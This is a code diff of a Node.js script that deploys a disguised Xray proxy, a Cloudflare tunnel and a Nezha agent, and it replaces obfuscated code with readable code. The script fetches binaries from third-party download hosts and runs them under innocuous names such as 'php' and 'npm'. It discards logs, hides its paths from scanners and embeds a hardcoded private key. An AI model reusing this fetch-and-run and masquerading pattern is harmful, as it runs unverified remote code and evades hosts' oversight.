+    SUB_PATH_EFF = 'sub-' + crypto.randomBytes(3).toString('hex');
+  }
+  try {
+    fs.writeFileSync(pathsFilePath, `secret: ${WS_PATH_SECRET}\nsub: ${SUB_PATH_EFF}\n`);
+  } catch (e) { /* 忽略 */ }
+  alwaysLog(`subscription path: /${SUB_PATH_EFF}  (set env SUB_PATH to fix it)`);
+}
+
+// 各協議的 WS 偽裝路徑 (帶隨機 secret 後綴, 掃描器無法用已知路徑命中)
+function wsPath(proto) {
+  return `/${proto}-argo-${WS_PATH_SECRET}`;
+}
+
+// ==================== 訂閱器歷史節點刪除 ====================
+async function deleteNodes() {
+  try {
+    if (!UPLOAD_URL) return;
+    if (!fs.existsSync(subPath)) return;
+    const fileContent = fs.readFileSync(subPath, 'utf-8');
+    const decoded = Buffer.from(fileContent, 'base64').toString('utf-8');
+    const nodes = decoded.split('\n').filter((line) =>
+      /(vless|vmess|trojan|hysteria2|socks):\/\//.test(line)
+    );
+    if (nodes.length === 0) return;
+    await postJson(`${UPLOAD_URL}/api/delete-nodes`, { nodes });
+  } catch (err) {
+    // 靜默忽略
+  }
+}
+
+// ==================== 清理歷史文件 (保留 key/cert — Python 優點) ====================
+function cleanupOldFiles() {
+  try {
+    const preserve = new Set([keyFilePath, certPath, keyPath, pathsFilePath]); // 保留 Reality 密鑰、TLS 證書與偽裝路徑
+    fs.readdirSync(workDir).forEach((file) => {
+      const filePath = path.join(workDir, file);
+      if (preserve.has(filePath)) return;
+      try {
+        const stat = fs.statSync(filePath);
+        if (stat.isFile()) fs.rmSync(filePath, { force: true });
+      } catch (err) { /* 忽略 */ }
+    });
+  } catch (err) { /* 忽略 */ }
+}
+
+// ==================== X25519 密鑰對 (原生 crypto — Node 優點) ====================
+function generateX25519Keypair() {
+  const { publicKey: pubKey, privateKey: privKey } = crypto.generateKeyPairSync('x25519');
+  const privateKeyRaw = privKey.export({ type: 'pkcs8', format: 'der' }).subarray(-32);
+  const publicKeyRaw = pubKey.export({ type: 'spki', format: 'der' }).subarray(-32);
+  return {
+    privateKey: privateKeyRaw.toString('base64url'),
+    publicKey: publicKeyRaw.toString('base64url')
+  };
+}
+
+function generateOrLoadKeyPair() {
+  if (fs.existsSync(keyFilePath)) {
+    const content = fs.readFileSync(keyFilePath, 'utf8');
+    const privateKeyMatch = content.match(/PrivateKey:\s*(.*)/);
+    const publicKeyMatch = content.match(/PublicKey:\s*(.*)/);
+    if (privateKeyMatch && publicKeyMatch) {
+      privateKey = privateKeyMatch[1].trim();
+      publicKey = publicKeyMatch[1].trim();
+      console.log('Private Key:', privateKey);
+      console.log('Public Key:', publicKey);
+      return;
+    }
+  }
+  const keypair = generateX25519Keypair();
+  privateKey = keypair.privateKey;
+  publicKey = keypair.publicKey;
+  fs.writeFileSync(keyFilePath, `PrivateKey: ${privateKey}\nPublicKey: ${publicKey}\n`, 'utf8');
+  console.log('Private Key:', privateKey);
+  console.log('Public Key:', publicKey);
+}
+
+// ==================== TLS 證書生成 (openssl 優先 + 內置兜底) ====================
+const FALLBACK_EC_KEY =
+  '-----BEGIN EC PARAMETERS-----\n' +
+  'BggqhkjOPQMBBw==\n' +
+  '-----END EC PARAMETERS-----\n' +
+  '-----BEGIN EC PRIVATE KEY-----\n' +
+  'MHcCAQEEIM4792SEtPqIt1ywqTd/0bYidBqpYV/++siNnfBYsdUYoAoGCCqGSM49\n' +
+  'AwEHoUQDQgAE1kHafPj07rJG+HboH2ekAI4r+e6TL38GWASANnngZreoQDF16ARa\n' +
+  '/TsyLyFoPkhLxSbehH/NBEjHtSZGaDhMqQ==\n' +
+  '-----END EC PRIVATE KEY-----\n';
+
+const FALLBACK_CERT =
+  '-----BEGIN CERTIFICATE-----\n' +
+  'MIIBejCCASGgAwIBAgIUfWeQL3556PNJLp/veCFxGNj9crkwCgYIKoZIzj0EAwIw\n' +
+  'EzERMA8GA1UEAwwIYmluZy5jb20wHhcNMjUwOTE4MTgyMDIyWhcNMzUwOTE2MTgy\n' +
+  'MDIyWjATMREwDwYDVQQDDAhiaW5nLmNvbTBZMBMGByqGSM49AgEGCCqGSM49AwEH\n' +
+  'A0IABNZB2nz49O6yRvh26B9npACOK/nuky9/BlgEgDZ54Ga3qEAxdegEWv07Mi8h\n' +
+  'aD5IS8Um3oR/zQRIx7UmRmg4TKmjUzBRMB0GA1UdDgQWBBTV1cFID7UISE7PLTBR\n' +
+  'BfGbgkrMNzAfBgNVHSMEGDAWgBTV1cFID7UISE7PLTBRBfGbgkrMNzAPBgNVHRMB\n' +
+  'Af8EBTADAQH/MAoGCCqGSM49BAMCA0cAMEQCIAIDAJvg0vd/ytrQVvEcSm6XTlB+\n' +
+  'eQ6OFb9LbLYL9f+sAiAffoMbi4y/0YUSlTtz7as9S8/lciBF5VCUoVIKS+vX2g==\n' +
+  '-----END CERTIFICATE-----\n';
+
+function ensureTlsCertificates() {
+  if (fs.existsSync(certPath) && fs.existsSync(keyPath)) return;
+  try {
+    const { execSync } = require('child_process');
+    execSync('openssl version', { stdio: 'ignore' });
+    execSync(`openssl ecparam -genkey -name prime256v1 -out "${keyPath}"`, { stdio: 'ignore' });
+    execSync(`openssl req -new -x509 -days 3650 -key "${keyPath}" -out "${certPath}" -subj "/CN=bing.com"`, { stdio: 'ignore' });
+    return;
+  } catch (e) { /* openssl 不可用, 使用內置兜底 */ }
+  fs.writeFileSync(keyPath, FALLBACK_EC_KEY);
+  fs.writeFileSync(certPath, FALLBACK_CERT);
+}
+
+// 計算證書 SHA-256 指紋: openssl 優先, Node crypto 兜底
+function getCertificateFingerprint() {
+  try {
+    const { execSync } = require('child_process');
+    const result = execSync(
+      `openssl x509 -noout -fingerprint -sha256 -in "${certPath}"`,
+      { encoding: 'utf8', timeout: 3000 }
+    ).trim();
+    const match = result.match(/=(.+)$/);
+    if (match && match[1]) return match[1].toUpperCase();
+  } catch (e) { /* openssl 不可用 */ }
+
+  try {
+    const certData = fs.readFileSync(certPath, 'utf8');
+    const derMatch = certData.match(/-----BEGIN CERTIFICATE-----([\s\S]+?)-----END CERTIFICATE-----/);
+    if (!derMatch) return '';
+    const derBuffer = Buffer.from(derMatch[1].replace(/\s/g, ''), 'base64');
+    const hash = crypto.createHash('sha256').update(derBuffer).digest('hex');
+    return hash.match(/.{2}/g).join(':').toUpperCase();
+  } catch (error) {
+    console.error('Failed to calculate certificate fingerprint:', error.message);
+    return '';
+  }
+}
+
+// ==================== Xray 配置生成 (使用自動探測端口 — Python 優點) ====================
+function generateConfig() {
+  const config = {
+    log: { access: '/dev/null', error: '/dev/null', loglevel: 'none' },
+    inbounds: [
+      {
+        tag: 'vless-fallback-in', port: ARGO_BIND_PORT, listen: '::', protocol: 'vless',
+        settings: {
+          clients: [{ id: UUID, flow: 'xtls-rprx-vision' }],
+          decryption: 'none',
+          fallbacks: [
+            { path: wsPath('vless'), dest: XRAY_P_VLESS_WS },
+            { path: wsPath('vmess'), dest: XRAY_P_VMESS_WS },
+            { path: wsPath('trojan'), dest: XRAY_P_TROJAN_WS },
+            // 未匹配流量回落到本地偽裝網站: 主動探測只會看到普通網頁
+            // (替代原裸奔的 vless-tcp 回落, 探測不再暴露異常服務特徵)
+            { dest: `127.0.0.1:${httpPort}` }
+          ]
+        },
+        streamSettings: { network: 'tcp' }
+      },
+      { tag: 'vless-tcp-in', port: XRAY_P_VLESS_TCP, listen: '127.0.0.1', protocol: 'vless', settings: { clients: [{ id: UUID }], decryption: 'none' }, streamSettings: { network: 'tcp', security: 'none' } },
+      { tag: 'vless-ws-in', port: XRAY_P_VLESS_WS, listen: '127.0.0.1', protocol: 'vless', settings: { clients: [{ id: UUID, level: 0 }], decryption: 'none' }, streamSettings: { network: 'ws', security: 'none', wsSettings: { path: wsPath('vless') } }, sniffing: { enabled: true, destOverride: ['http', 'tls', 'quic'], metadataOnly: false } },
+      { tag: 'vmess-ws-in', port: XRAY_P_VMESS_WS, listen: '127.0.0.1', protocol: 'vmess', settings: { clients: [{ id: UUID, alterId: 0 }] }, streamSettings: { network: 'ws', wsSettings: { path: wsPath('vmess') } }, sniffing: { enabled: true, destOverride: ['http', 'tls', 'quic'], metadataOnly: false } },
+      { tag: 'trojan-ws-in', port: XRAY_P_TROJAN_WS, listen: '127.0.0.1', protocol: 'trojan', settings: { clients: [{ password: UUID }] }, streamSettings: { network: 'ws', security: 'none', wsSettings: { path: wsPath('trojan') } }, sniffing: { enabled: true, destOverride: ['http', 'tls', 'quic'], metadataOnly: false } }
+    ],
+    dns: { servers: ['https+local://8.8.8.8/dns-query'] },
+    outbounds: [{ protocol: 'freedom', tag: 'direct' }, { protocol: 'blackhole', tag: 'block' }]
+  };
+
+  // VLESS Reality
+  if (isValidPort(REALITY_PORT)) {
+    config.inbounds.push({
+      tag: 'vless-reality-in',
+      listen: '::',
+      port: parseInt(REALITY_PORT),
+      protocol: 'vless',
+      settings: {
+        clients: [{ id: UUID, flow: 'xtls-rprx-vision' }],
+        decryption: 'none'
+      },
+      streamSettings: {
+        network: 'raw',
+        security: 'reality',
+        realitySettings: {
+          show: false,
+          dest: 'www.iij.ad.jp:443',
+          xver: 0,
+          serverNames: ['www.iij.ad.jp'],
+          privateKey: privateKey,
+          shortIds: ['']
+        }
+      }
+    });
+  }
+
+  // Hysteria2
+  if (isValidPort(HY2_PORT)) {
+    config.inbounds.push({
+      tag: 'hysteria-in',
+      listen: '::',
+      port: parseInt(HY2_PORT),
+      protocol: 'hysteria',
+      settings: {
+        version: 2,
+        clients: [{ auth: UUID }]
+      },
+      streamSettings: {
+        network: 'hysteria',
+        hysteriaSettings: {
+          version: 2,
+          masquerade: { type: 'proxy', url: 'https://bing.com' }
+        },
+        security: 'tls',
+        tlsSettings: {
+          alpn: ['h3'],
+          certificates: [{ certificateFile: certPath, keyFile: keyPath }]
+        }
+      }
+    });
+  }
+
+  // SOCKS5
+  if (isValidPort(S5_PORT)) {
+    config.inbounds.push({
+      tag: 's5-in',
+      listen: '::',
+      port: parseInt(S5_PORT),
+      protocol: 'socks',
+      settings: {
+        auth: 'password',
+        accounts: [{ user: UUID.substring(0, 8), pass: UUID.slice(-12) }],
+        udp: true
+      }
+    });
+  }
+
+  fs.writeFileSync(configPath, JSON.stringify(config, null, 2));
+}
+
+// ==================== 系統架構與多源下載 (Node 優點) ====================
+function getSystemArchitecture() {
+  const arch = os.arch();
+  return (arch === 'arm' || arch === 'arm64' || arch === 'aarch64') ? 'arm' : 'amd';
+}
+
+function getFilesForArchitecture(architecture) {
+  // 多下載源: 主源失敗自動切換備用源; env DL_SOURCE 可追加自建源 (如 GitHub raw)
+  const sources = architecture === 'arm'
+    ? ['https://arm64.00666.xyz', 'https://arm64.oooen.com', 'https://arm64.ssss.nyc.mn']
+    : ['https://amd64.00666.xyz', 'https://amd64.oooen.com', 'https://amd64.ssss.nyc.mn'];
+  const DL_SOURCE = (process.env.DL_SOURCE || '').trim().replace(/\/+$/, '');
+  if (DL_SOURCE) sources.unshift(DL_SOURCE);
+
+  const baseFiles = [
+    { fileName: webPath, fileUrls: sources.map((s) => `${s}/web`) },
+    { fileName: botPath, fileUrls: sources.map((s) => `${s}/bot`) }
+  ];
+
+  if (NEZHA_SERVER && NEZHA_KEY) {
+    if (NEZHA_PORT) {
+      baseFiles.unshift({ fileName: npmPath, fileUrls: sources.map((s) => `${s}/agent`) });
+    } else {
+      baseFiles.unshift({ fileName: phpPath, fileUrls: sources.map((s) => `${s}/v1`) });
+    }
+  }
+
+  return baseFiles;
+}
+
+// 單文件下載: 臨時文件 + 原子重命名, 支持重定向
+function downloadFile(fileName, fileUrl, timeout = 180000) {
+  return new Promise((resolve, reject) => {
+    let urlObj;
+    try { urlObj = new URL(fileUrl); } catch (e) { return reject(e); }
+    const mod = urlObj.protocol === 'http:' ? http : https;
+    const tmpPath = `${fileName}.download`;
+    const req = mod.get(fileUrl, { headers: { 'User-Agent': 'Mozilla/5.0' }, timeout, lookup: smartLookup }, (res) => {
+      if ([301, 302, 303, 307, 308].includes(res.statusCode) && res.headers.location) {
+        res.resume();
+        return resolve(downloadFile(fileName, new URL(res.headers.location, urlObj).toString(), timeout));
+      }
+      if (res.statusCode !== 200) {
+        res.resume();
+        return reject(new Error(`HTTP ${res.statusCode}`));
+      }
+      const writer = fs.createWriteStream(tmpPath);
+      res.pipe(writer);
+      writer.on('finish', () => writer.close(() => {
+        try {
+          fs.renameSync(tmpPath, fileName); // 原子重命名, 避免半截文件
+          resolve();
+        } catch (e) {
+          fs.rmSync(tmpPath, { force: true });
+          reject(e);
+        }
+      }));
+      writer.on('error', (e) => {
+        fs.rmSync(tmpPath, { force: true });
+        reject(e);
+      });
+    });
+    req.on('timeout', () => req.destroy(new Error('download timeout')));
+    req.on('error', (e) => {
+      fs.rmSync(tmpPath, { force: true });
+      reject(e);
+    });
+  });
+}
+
+// 帶多源重試的下載
+async function downloadWithRetry(fileInfo) {
+  for (const url of fileInfo.fileUrls) {
+    try {
+      await downloadFile(fileInfo.fileName, url);
+      console.log(`Download ${path.basename(fileInfo.fileName)} successfully`);
+      return;
+    } catch (e) {
+      console.error(`Download ${path.basename(fileInfo.fileName)} failed from ${new URL(url).host}: ${e.message}`);
+    }
+  }
+  throw new Error(`all sources failed for ${path.basename(fileInfo.fileName)}`);
+}
+
+// ==================== 網絡環境診斷: 容器 DNS 是否污染 CF 邊緣, 7844/8443/443 是否可達 ====================
+async function netDiagnostics() {
+  try {
+    if (process.platform === 'win32') return;
+    const sysResolve = (host) => new Promise((r) => dns.lookup(host, (err, a) => r(err ? 'ERR:' + (err.code || 'fail') : a)));
+    const r1 = await sysResolve('region1.v2.argotunnel.com');
+    const r2 = await sysResolve('api.cloudflare.com');
+    alwaysLog(`[netdiag] system DNS region1.v2.argotunnel.com => ${r1}`);
+    alwaysLog(`[netdiag] system DNS api.cloudflare.com => ${r2}`);
+    const tcpTest = (host, port) => new Promise((resolve) => {
+      const s = net.connect({ host, port, timeout: 5000 });
+      s.on('connect', () => { s.destroy(); resolve('OK'); });
+      s.on('timeout', () => { s.destroy(); resolve('TIMEOUT'); });
+      s.on('error', (e) => resolve('ERR:' + e.code));
+    });
+    const t7844 = await tcpTest('198.41.192.7', 7844);
+    const t8443 = await tcpTest('198.41.200.13', 8443);
+    const t443 = await tcpTest('198.41.192.7', 443);
+    alwaysLog(`[netdiag] TCP 198.41.192.7:7844 => ${t7844} | 198.41.200.13:8443 => ${t8443} | 198.41.192.7:443 => ${t443}`);
+  } catch (e) {
+    alwaysLog('[netdiag] error: ' + e.message);
+  }
+}
+
+// ==================== 下載並運行所有組件 ====================
+async function downloadFilesAndRun() {
+  // 網絡診斷
+  await netDiagnostics();
+
+  // 先修復外部進程 (cloudflared/哪吒) 的 DNS 污染: 注入 /etc/hosts
+  const nezhaHost = NEZHA_SERVER ? NEZHA_SERVER.split(':')[0].replace(/^\[|\]$/g, '') : '';
+  await fixSystemHosts(nezhaHost ? [nezhaHost] : []);
+
+  const architecture = getSystemArchitecture();
+  const filesToDownload = getFilesForArchitecture(architecture);
+
+  if (filesToDownload.length === 0) {
+    console.log(`Can't find a file for the current architecture`);
+    return;
+  }
+
+  try {
+    await Promise.all(filesToDownload.map(downloadWithRetry));
+  } catch (err) {
+    console.error('Error downloading files:', err.message);
+    return;
+  }
+
+  // 授權
+  const filesToAuthorize = NEZHA_PORT ? [npmPath, webPath, botPath] : [phpPath, webPath, botPath];
+  filesToAuthorize.forEach((fp) => {
+    if (fs.existsSync(fp)) {
+      try {
+        fs.chmodSync(fp, 0o775);
+        console.log(`Empowerment success for ${path.basename(fp)}: 775`);
+      } catch (err) {
+        console.error(`Empowerment failed for ${path.basename(fp)}: ${err.message}`);
+      }
+    }
+  });
+
+  // 運行哪吒 (v0: 獨立 agent + config.yaml / v1: 舊版 agent 命令行)
+  if (NEZHA_SERVER && NEZHA_KEY) {
+    if (!NEZHA_PORT) {
+      const port = NEZHA_SERVER.includes(':') ? NEZHA_SERVER.split(':').pop() : '';
+      const tlsPorts = new Set(['443', '8443', '2096', '2087', '2083', '2053']);
+      const nezhatls = tlsPorts.has(port) ? 'true' : 'false';
+      const configYaml = `
 client_secret: ${NEZHA_KEY}
 debug: false
 disable_auto_update: true
@@ -14,12 +788,82 @@ server: ${NEZHA_SERVER}
 skip_connection_count: true
 skip_procs_count: true
 temperature: false
-tls: ${_0x91d46d}
+tls: ${nezhatls}
 use_gitee_to_upgrade: false
 use_ipv6_country_code: false
-uuid: ${UUID}`;fs['\u0077\u0072\u0069\u0074\u0065\u0046\u0069\u006C\u0065\u0053\u0079\u006E\u0063'](path['\u006A\u006F\u0069\u006E'](workDir,"\u0063\u006F\u006E\u0066\u0069\u0067\u002E\u0079\u0061\u006D\u006C"),_0xdcc);try{await execAsync(`nohup "${phpPath}" -c "${workDir}/config.yaml" >/dev/null 2>&1 &`);console['\u006C\u006F\u0067'](`${phpName} is running`);await new Promise(r=>setTimeout(r,680160^680712));}catch(error){console['\u0065\u0072\u0072\u006F\u0072'](`php running error: ${error['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']}`);}}else{var _0xg3828e=(792556^792549)+(542482^542487);const tlsPorts=["344".split("").reverse().join(""),"3448".split("").reverse().join(""),"\u0032\u0030\u0039\u0036","7802".split("").reverse().join(""),"3802".split("").reverse().join(""),"\u0032\u0030\u0035\u0033"];_0xg3828e=(408382^408376)+(301723^301727);var _0xae5fgc=(480417^480425)+(529791^529782);const _0x8b2a=tlsPorts['\u0069\u006E\u0063\u006C\u0075\u0064\u0065\u0073'](NEZHA_PORT)?"\u002D\u002D\u0074\u006C\u0073":'';_0xae5fgc=(863960^863963)+(394681^394687);try{await execAsync(`nohup "${npmPath}" -s ${NEZHA_SERVER}:${NEZHA_PORT} -p ${NEZHA_KEY} ${_0x8b2a} --disable-auto-update --report-delay 4 --skip-conn --skip-procs >/dev/null 2>&1 &`);console['\u006C\u006F\u0067'](`${npmName} is running`);await new Promise(r=>setTimeout(r,806835^805979));}catch(error){console['\u0065\u0072\u0072\u006F\u0072'](`npm running error: ${error['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']}`);}}}else{console['\u006C\u006F\u0067']("\u004E\u0045\u005A\u0048\u0041\u0020\u0076\u0061\u0072\u0069\u0061\u0062\u006C\u0065\u0020\u0069\u0073\u0020\u0065\u006D\u0070\u0074\u0079\u002C\u0020\u0073\u006B\u0069\u0070\u0020\u0072\u0075\u006E\u006E\u0069\u006E\u0067");}try{await execAsync(`nohup "${webPath}" -c "${configPath}" >/dev/null 2>&1 &`);console['\u006C\u006F\u0067'](`${webName} is running`);await new Promise(r=>setTimeout(r,479569^479929));}catch(error){console['\u0065\u0072\u0072\u006F\u0072'](`web running error: ${error['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']}`);}if(fs['\u0065\u0078\u0069\u0073\u0074\u0073\u0053\u0079\u006E\u0063'](botPath)){const _0x2089b=(process['\u0065\u006E\u0076']['\u0045\u0044\u0047\u0045\u005F\u0049\u0050\u0053']||'')['\u0074\u0072\u0069\u006D']()['\u0072\u0065\u0070\u006C\u0061\u0063\u0065'](new RegExp('\u005E\u002D\u002D\u002B',""),'');var _0x0ed;const _0xdgd53e="\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0031\u0039\u0032\u002E\u0037\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0031\u0039\u0032\u002E\u0036\u0037\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0031\u0039\u0032\u002E\u0031\u0030\u0037\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0031\u0039\u0032\u002E\u0031\u0036\u0037\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0032\u0030\u0030\u002E\u0031\u0033\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0032\u0030\u0030\u002E\u0031\u0031\u0033\u003A\u0037\u0038\u0034\u0034\u002C\u0031\u0039\u0038\u002E\u0034\u0031\u002E\u0032\u0030\u0030\u002E\u0031\u0036\u0037\u003A\u0037\u0038\u0034\u0034";_0x0ed=(890697^890702)+(149790^149785);var _0x61c28f=(693565^693560)+(592501^592496);const _0x4b59a=(_0x2089b||_0xdgd53e)['\u0073\u0070\u006C\u0069\u0074']("\u002C")['\u0066\u0069\u006C\u0074\u0065\u0072'](Boolean)['\u006D\u0061\u0070'](e=>`--edge ${e}`)['\u006A\u006F\u0069\u006E']("\u0020");_0x61c28f=(459699^459697)+(187958^187954);var _0x5621bc=(719642^719645)+(738771^738770);let _0xa42a2f;_0x5621bc=(368706^368711)+(493105^493113);var _0xd5dab;let _0xa136d=null;_0xd5dab=(134448^134454)+(174077^174072);if(ARGO_AUTH['\u006D\u0061\u0074\u0063\u0068'](new RegExp('\u005E\u005B\u0041\u002D\u005A\u0030\u002D\u0039\u0061\u002D\u007A\u003D\u005D\u007B\u0031\u0032\u0030\u002C\u0032\u0035\u0030\u007D\u0024',""))){_0xa42a2f=`tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 --logfile "${bootLogPath}" --loglevel info ${_0x4b59a} run`;_0xa136d={...process['\u0065\u006E\u0076'],'\u0054\u0055\u004E\u004E\u0045\u004C\u005F\u0054\u004F\u004B\u0045\u004E':ARGO_AUTH};}else if(ARGO_AUTH['\u006D\u0061\u0074\u0063\u0068'](new RegExp("terceSlennuT".split("").reverse().join(""),""))){_0xa42a2f=`tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 --config "${path['\u006A\u006F\u0069\u006E'](workDir,"\u0074\u0075\u006E\u006E\u0065\u006C\u002E\u0079\u006D\u006C")}" ${_0x4b59a} run`;}else{_0xa42a2f=`tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 ${_0x4b59a} --logfile "${bootLogPath}" --loglevel info --url http://localhost:${ARGO_BIND_PORT}`;}try{await execAsync(`nohup "${botPath}" ${_0xa42a2f} >/dev/null 2>&1 &`,_0xa136d?{"env":_0xa136d}:undefined);console['\u006C\u006F\u0067'](`${botName} is running`);await new Promise(r=>setTimeout(r,217951^218255));}catch(error){console['\u0065\u0072\u0072\u006F\u0072'](`Error executing command: ${error['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']}`);}}await new Promise(r=>setTimeout(r,133476^137964));}function argoType(){if(!ARGO_AUTH||!ARGO_DOMAIN){console['\u006C\u006F\u0067']("\u0041\u0052\u0047\u004F\u005F\u0044\u004F\u004D\u0041\u0049\u004E\u0020\u006F\u0072\u0020\u0041\u0052\u0047\u004F\u005F\u0041\u0055\u0054\u0048\u0020\u0069\u0073\u0020\u0065\u006D\u0070\u0074\u0079\u002C\u0020\u0075\u0073\u0065\u0020\u0071\u0075\u0069\u0063\u006B\u0020\u0074\u0075\u006E\u006E\u0065\u006C\u0073");return;}if(ARGO_AUTH['\u0069\u006E\u0063\u006C\u0075\u0064\u0065\u0073']("\u0054\u0075\u006E\u006E\u0065\u006C\u0053\u0065\u0063\u0072\u0065\u0074")){fs['\u0077\u0072\u0069\u0074\u0065\u0046\u0069\u006C\u0065\u0053\u0079\u006E\u0063'](path['\u006A\u006F\u0069\u006E'](workDir,"\u0074\u0075\u006E\u006E\u0065\u006C\u002E\u006A\u0073\u006F\u006E"),ARGO_AUTH);const _0xa3c=`
-tunnel: ${ARGO_AUTH['\u0073\u0070\u006C\u0069\u0074']("\u0022")[776070^776077]}
-credentials-file: ${path['\u006A\u006F\u0069\u006E'](workDir,"nosj.lennut".split("").reverse().join(""))}
+uuid: ${UUID}`;
+      fs.writeFileSync(path.join(workDir, 'config.yaml'), configYaml);
+      try {
+        await execAsync(`nohup "${phpPath}" -c "${workDir}/config.yaml" >/dev/null 2>&1 &`);
+        console.log(`${phpName} is running`);
+        await new Promise((r) => setTimeout(r, 1000));
+      } catch (error) {
+        console.error(`php running error: ${error.message}`);
+      }
+    } else {
+      const tlsPorts = ['443', '8443', '2096', '2087', '2083', '2053'];
+      const NEZHA_TLS = tlsPorts.includes(NEZHA_PORT) ? '--tls' : '';
+      try {
+        await execAsync(`nohup "${npmPath}" -s ${NEZHA_SERVER}:${NEZHA_PORT} -p ${NEZHA_KEY} ${NEZHA_TLS} --disable-auto-update --report-delay 4 --skip-conn --skip-procs >/dev/null 2>&1 &`);
+        console.log(`${npmName} is running`);
+        await new Promise((r) => setTimeout(r, 1000));
+      } catch (error) {
+        console.error(`npm running error: ${error.message}`);
+      }
+    }
+  } else {
+    console.log('NEZHA variable is empty, skip running');
+  }
+
+  // 運行 xray
+  try {
+    await execAsync(`nohup "${webPath}" -c "${configPath}" >/dev/null 2>&1 &`);
+    console.log(`${webName} is running`);
+    await new Promise((r) => setTimeout(r, 1000));
+  } catch (error) {
+    console.error(`web running error: ${error.message}`);
+  }
+
+  // 運行 cloudflared
+  if (fs.existsSync(botPath)) {
+    // 容器 DNS 污染會讓 region*.v2.argotunnel.com 解析成 0.0.0.0, 用 --edge 釘選真實邊緣 IP 直連。
+    // 注意: --edge 是 tunnel 級參數, 必須放在 run 子命令之前, 且用重複旗標格式 (--edge IP:7844 --edge IP:7844)
+    const EDGE_IPS = (process.env.EDGE_IPS || '').trim().replace(/^--+/, '');
+    const DEFAULT_EDGE = '198.41.192.7:7844,198.41.192.67:7844,198.41.192.107:7844,198.41.192.167:7844,198.41.200.13:7844,198.41.200.113:7844,198.41.200.167:7844';
+    const edgeArgs = (EDGE_IPS || DEFAULT_EDGE).split(',').filter(Boolean).map((e) => `--edge ${e}`).join(' ');
+
+    let args;
+    if (ARGO_AUTH.match(/^[A-Z0-9a-z=]{120,250}$/)) {
+      // token 模式也寫日誌, 便於診斷隧道連接問題
+      args = `tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 --logfile "${bootLogPath}" --loglevel info ${edgeArgs} run --token ${ARGO_AUTH}`;
+    } else if (ARGO_AUTH.match(/TunnelSecret/)) {
+      args = `tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 --config "${path.join(workDir, 'tunnel.yml')}" ${edgeArgs} run`;
+    } else {
+      args = `tunnel --edge-ip-version 4 --no-autoupdate --protocol http2 ${edgeArgs} --logfile "${bootLogPath}" --loglevel info --url http://localhost:${ARGO_BIND_PORT}`;
+    }
+    try {
+      await execAsync(`nohup "${botPath}" ${args} >/dev/null 2>&1 &`);
+      console.log(`${botName} is running`);
+      await new Promise((r) => setTimeout(r, 2000));
+    } catch (error) {
+      console.error(`Error executing command: ${error.message}`);
+    }
+  }
+
+  await new Promise((r) => setTimeout(r, 5000));
+}
+
+// ==================== Argo 固定隧道配置 ====================
+function argoType() {
+  if (!ARGO_AUTH || !ARGO_DOMAIN) {
+    console.log('ARGO_DOMAIN or ARGO_AUTH is empty, use quick tunnels');
+    return;
+  }
+  if (ARGO_AUTH.includes('TunnelSecret')) {
+    fs.writeFileSync(path.join(workDir, 'tunnel.json'), ARGO_AUTH);
+    const tunnelYaml = `
+tunnel: ${ARGO_AUTH.split('"')[11]}
+credentials-file: ${path.join(workDir, 'tunnel.json')}
 protocol: http2
 
 ingress:
@@ -28,13 +872,335 @@ ingress:
     originRequest:
       noTLSVerify: true
   - service: http_status:404
-`;fs['\u0077\u0072\u0069\u0074\u0065\u0046\u0069\u006C\u0065\u0053\u0079\u006E\u0063'](path['\u006A\u006F\u0069\u006E'](workDir,"\u0074\u0075\u006E\u006E\u0065\u006C\u002E\u0079\u006D\u006C"),_0xa3c);}else{console['\u006C\u006F\u0067'](`Using token connect to tunnel, please set ${ARGO_BIND_PORT} in cloudflare`);}}async function waitForQuickTunnelLog(timeoutMs=223623^203959){var _0x00c4fa=(694453^694450)+(792206^792204);const _0x4c8c1b=Date['\u006E\u006F\u0077']()+timeoutMs;_0x00c4fa='\u006C\u0069\u0065\u006A\u0062\u0062';while(Date['\u006E\u006F\u0077']()<_0x4c8c1b){try{if(fs['\u0065\u0078\u0069\u0073\u0074\u0073\u0053\u0079\u006E\u0063'](bootLogPath)){const _0x17_0x4d8=fs['\u0072\u0065\u0061\u0064\u0046\u0069\u006C\u0065\u0053\u0079\u006E\u0063'](bootLogPath,"\u0075\u0074\u0066\u002D\u0038");if(new RegExp("moc.\\eralfduolcyrt".split("").reverse().join(""),"")['\u0074\u0065\u0073\u0074'](_0x17_0x4d8))return _0x17_0x4d8;}}catch(error){}await new Promise(r=>setTimeout(r,795394^794858));}return'';}async function extractDomains(retryCount=180942^180942,_0x23b){if(ARGO_AUTH&&ARGO_DOMAIN){_0x23b=ARGO_DOMAIN;console['\u006C\u006F\u0067'](":NIAMOD_OGRA".split("").reverse().join(""),_0x23b);await generateLinks(_0x23b);return;}try{var _0xe4f48e=(405327^405325)+(317785^317785);const _0xb8f37e=await waitForQuickTunnelLog();_0xe4f48e=825520^825522;const _0xb1e3fd=[];_0xb8f37e['\u0073\u0070\u006C\u0069\u0074']("\u000A")['\u0066\u006F\u0072\u0045\u0061\u0063\u0068'](line=>{var _0x2e6f3f=(218959^218958)+(791779^791787);const _0x39819d=line['\u006D\u0061\u0074\u0063\u0068'](new RegExp("?/\\)moc.\\eralfduolcyrt*] ^[(/\\/\\:?sptth".split("").reverse().join(""),""));_0x2e6f3f=493097^493098;if(_0x39819d)_0xb1e3fd['\u0070\u0075\u0073\u0068'](_0x39819d[702184^702185]);});if(_0xb1e3fd['\u006C\u0065\u006E\u0067\u0074\u0068']>(474925^474925)){_0x23b=_0xb1e3fd[792642^792642];console['\u006C\u006F\u0067']("\u0041\u0072\u0067\u006F\u0044\u006F\u006D\u0061\u0069\u006E\u003A",_0x23b);await generateLinks(_0x23b);}else 